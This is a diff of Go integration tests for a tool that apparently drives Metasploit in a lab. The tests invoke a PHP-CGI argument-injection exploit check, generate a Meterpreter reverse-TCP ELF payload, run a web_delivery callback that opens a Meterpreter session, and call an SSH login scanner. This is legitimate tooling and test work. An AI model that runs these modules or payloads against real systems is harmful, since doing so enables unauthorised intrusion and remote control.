@@ -19,21 +19,9 @@ import (
 	"github.com/jolovicdev/hayduk/internal/protocol"
 )
 
-// stagingDirForTest is the directory the lab's msf container bind-mounts at
-// the same path (scripts/msf/compose.yaml). Tests that transfer bytes skip
-// when it is absent.
-func stagingDirForTest(t *testing.T) string {
+func postEngine(t *testing.T) *Engine {
 	t.Helper()
-	dir := envOr("HAYDUK_STAGING", "/tmp/hayduk-staging")
-	if info, err := os.Stat(dir); err != nil || !info.IsDir() {
-		t.Skipf("staging dir %s missing; start the lab with scripts/msf/up.sh", dir)
-	}
-	return dir
-}
-
-func postEngine(t *testing.T, staging string) *Engine {
-	t.Helper()
-	e := New(Config{StagingDir: staging})
+	e := New(Config{})
 	t.Cleanup(e.Shutdown)
 	if err := e.Connect(context.Background(), integrationEnv(t)); err != nil {
 		t.Fatalf("connect: %+v", err)
@@ -65,7 +53,7 @@ func TestIntegrationModuleCheckLive(t *testing.T) {
 	if target == "" {
 		t.Skip("MSF_SCAN_TARGET not set")
 	}
-	e := postEngine(t, "")
+	e := postEngine(t)
 	raw, eb := e.Exec(context.Background(), "integration-op", protocol.MethodModuleCheck, json.RawMessage(`{
 		"type":"exploit","name":"multi/http/php_cgi_arg_injection",
 		"options":{"RHOSTS":"`+target+`","RPORT":80,"TARGETURI":"/"}}`))
@@ -90,7 +78,7 @@ func TestIntegrationModuleCheckLive(t *testing.T) {
 // Payload bytes ride the RPC reply: an ELF generated against a remote-style
 // daemon must arrive intact, not as a path on the msfrpcd host.
 func TestIntegrationPayloadGenerateBytes(t *testing.T) {
-	e := postEngine(t, "")
+	e := postEngine(t)
 	raw, eb := e.Exec(context.Background(), "", protocol.MethodPayloadGenerate, json.RawMessage(`{
 		"payload":"linux/x64/meterpreter/reverse_tcp","format":"elf",
 		"options":{"LHOST":"127.0.0.1","LPORT":4444}}`))
@@ -114,7 +102,7 @@ func TestIntegrationPayloadGenerateBytes(t *testing.T) {
 }
 
 func TestIntegrationWorkspaceAddDeleteLive(t *testing.T) {
-	e := postEngine(t, "")
+	e := postEngine(t)
 	const name = "hayduk-it-post"
 	if _, eb := e.Exec(context.Background(), "", protocol.MethodWorkspaceAdd,
 		json.RawMessage(`{"name":"`+name+`"}`)); eb != nil {
@@ -145,18 +133,14 @@ func TestIntegrationWorkspaceAddDeleteLive(t *testing.T) {
 
 // The full delivery loop against the live lab: web_delivery serves an ELF,
 // the module's own one-liner runs on this machine, the callback opens a
-// meterpreter session, and browser-style file transfers round-trip through
-// the shared staging directory. Requires the lab (up.sh --with-vulnbox).
+// meterpreter session, and browser-style file transfers round-trip directly
+// over the Meterpreter channel. Requires the lab (up.sh --with-vulnbox).
 func TestIntegrationWebDeliveryCallbackAndTransfers(t *testing.T) {
-	staging := stagingDirForTest(t)
 	callback := os.Getenv("MSF_CALLBACK_HOST")
 	if callback == "" {
 		t.Skip("MSF_CALLBACK_HOST not set (the msf container's docker-network address)")
 	}
-	e := postEngine(t, staging)
-	if e.State().Connection.FileStaging != "local" {
-		t.Fatalf("fileStaging %q, want local", e.State().Connection.FileStaging)
-	}
+	e := postEngine(t)
 
 	// the daemon runs in a container: both the delivery server and the
 	// handler must bind its docker-network address, which this host reaches
@@ -293,8 +277,7 @@ func TestIntegrationSSHUpgradeAndFileTools(t *testing.T) {
 	if target == "" || callback == "" {
 		t.Skip("MSF_SSH_TARGET / MSF_CALLBACK_HOST not set")
 	}
-	staging := stagingDirForTest(t)
-	e := postEngine(t, staging)
+	e := postEngine(t)
 
 	_, eb := e.Exec(context.Background(), "integration-op", protocol.MethodModuleExecute, json.RawMessage(`{
 		"type":"auxiliary","name":"scanner/ssh/ssh_login",
